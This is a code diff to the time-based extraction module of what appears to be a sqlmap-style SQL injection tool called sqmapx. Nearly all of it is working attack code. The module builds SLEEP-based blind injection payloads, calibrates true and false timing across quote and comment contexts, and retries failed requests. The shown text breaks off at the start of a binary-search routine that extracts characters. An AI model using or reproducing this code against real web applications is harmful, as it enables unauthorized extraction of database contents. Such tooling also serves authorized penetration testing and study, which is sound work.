@@ -1,8 +1,8 @@
-import asyncio
+from typing import Optional
+from loguru import logger as log
 from sqmapx.core.dbms import DBMS
-from sqmapx.utils.logger import setup_logger
+from sqmapx.core.extractor import QUOTE_CONTEXTS
 
-log = setup_logger()
 
 class TimeExtractor:
     def __init__(self, requester, method, url, param, params, dbms_name,
@@ -17,62 +17,74 @@ class TimeExtractor:
         self.baseline = baseline
         self.threshold = 1.0
         self.base_value = ""
+        self.quote_char = "'"
+        self.comment = "--"
         self.max_len = 200
 
-    async def _send(self, payload: str) -> float:
+    async def _send(self, payload: str) -> Optional[float]:
         p = dict(self.params)
         p[self.param] = payload
         if self.method == "GET":
             r = await self.req.request("GET", self.url, params=p)
         else:
             r = await self.req.request(self.method, self.url, data=p)
-        return r["elapsed"] if r else 0.0
+        return r["elapsed"] if r is not None else None
 
     async def _check(self, sql: str) -> bool:
-        if self.dbms.name == "sqlite":
-            payload = f"{self.base_value}' AND (CASE WHEN ({sql}) THEN SLEEP({self.sleep_seconds}) ELSE 0 END)--"
-        else:
-            sleep_expr = self.dbms.sleep_expr(self.sleep_seconds).format(cond=sql)
-            payload = f"{self.base_value}' AND {sleep_expr}--"
-        elapsed = await self._send(payload)
-        log.info(f"[time-dbg] payload={payload[:120]} elapsed={elapsed:.2f} threshold={self.threshold:.2f}")
-        return elapsed > self.threshold
+        payload = self.dbms.sleep_payload(
+            self.base_value, sql, self.sleep_seconds, self.quote_char, self.comment
+        )
+        for attempt in range(3):
+            elapsed = await self._send(payload)
+            if elapsed is not None:
+                log.debug(
+                    f"[time-dbg] payload={payload[:120]} "
+                    f"elapsed={elapsed:.2f} threshold={self.threshold:.2f}"
+                )
+                return elapsed > self.threshold
+            log.debug(f"Time extraction request failed (attempt {attempt + 1}/3): {payload[:60]}")
+        raise RuntimeError("Target became unreachable during time-based extraction")
 
     async def calibrate(self) -> bool:
-        # Try candidate baselines in order — 1, 2, 3 are valid IDs in our test DB
-        # and any real one. Empty / 0 usually returns no rows and can't trigger SLEEP.
-        for base in ["1", "2", "3"]:
-            p = dict(self.params)
-            p[self.param] = base
-            r = await self.req.request("GET", self.url, params=p) if self.method == "GET" \
-                else await self.req.request(self.method, self.url, data=p)
-            if not r:
-                continue
+        for quote_char, comment in QUOTE_CONTEXTS:
+            for base in ["1", "2", "3"]:
+                p = dict(self.params)
+                p[self.param] = base
+                r = (await self.req.request("GET", self.url, params=p) if self.method == "GET"
+                     else await self.req.request(self.method, self.url, data=p))
+                if not r:
+                    continue
 
-            self.base_value = base
-            self.baseline = r["elapsed"]
-            self.threshold = max(1.0, self.baseline + self.sleep_seconds * 0.5)
+                self.base_value = base
+                self.quote_char = quote_char
+                self.comment = comment
+                self.baseline = r["elapsed"]
+                self.threshold = max(1.0, self.baseline + self.sleep_seconds * 0.5)
 
-            if self.dbms.name == "sqlite":
-                t_payload = f"{base}' AND (CASE WHEN (1=1) THEN SLEEP({self.sleep_seconds}) ELSE 0 END)--"
-                f_payload = f"{base}' AND (CASE WHEN (1=2) THEN SLEEP({self.sleep_seconds}) ELSE 0 END)--"
-            else:
-                t_payload = f"{base}' AND {self.dbms.sleep_expr(self.sleep_seconds).format(cond='1=1')}--"
-                f_payload = f"{base}' AND {self.dbms.sleep_expr(self.sleep_seconds).format(cond='1=2')}--"
+                t_payload = self.dbms.sleep_payload(base, "1=1", self.sleep_seconds, quote_char, comment)
+                f_payload = self.dbms.sleep_payload(base, "1=2", self.sleep_seconds, quote_char, comment)
 
-            t_elapsed = await self._send(t_payload)
-            f_elapsed = await self._send(f_payload)
+                t_elapsed = await self._send(t_payload)
+                f_elapsed = await self._send(f_payload)
+                if t_elapsed is None or f_elapsed is None:
+                    continue
 
-            log.info(f"[time-dbg] base='{base}' true={t_elapsed:.2f}s false={f_elapsed:.2f}s threshold={self.threshold:.2f}")
+                log.debug(
+                    f"[time-dbg] base='{base}' quote='{quote_char}' "
+                    f"true={t_elapsed:.2f}s false={f_elapsed:.2f}s threshold={self.threshold:.2f}"
+                )
 
-            if t_elapsed > self.threshold and f_elapsed < self.threshold:
-                log.success(f"[time] calibrated with base='{base}': sleep={t_elapsed:.2f}s baseline={f_elapsed:.2f}s")
-                return True
+                if t_elapsed > self.threshold and f_elapsed < self.threshold:
+                    log.success(
+                        f"[time] calibrated with base='{base}' quote='{quote_char}': "
+                        f"sleep={t_elapsed:.2f}s baseline={f_elapsed:.2f}s"
+                    )
+                    return True
 
-        log.warning("Calibration failed on all base values")
+        log.warning("Calibration failed on all base values and quote contexts")
         return False
 
-    async def _extract_char(self, expr: str, pos: int) -> str:
+    async def _extract_char(self, expr: str, pos: int) -> Optional[str]:
         sub = self.dbms.substr(expr, pos, 1)
         lo, hi = 32, 126
         while lo < hi:
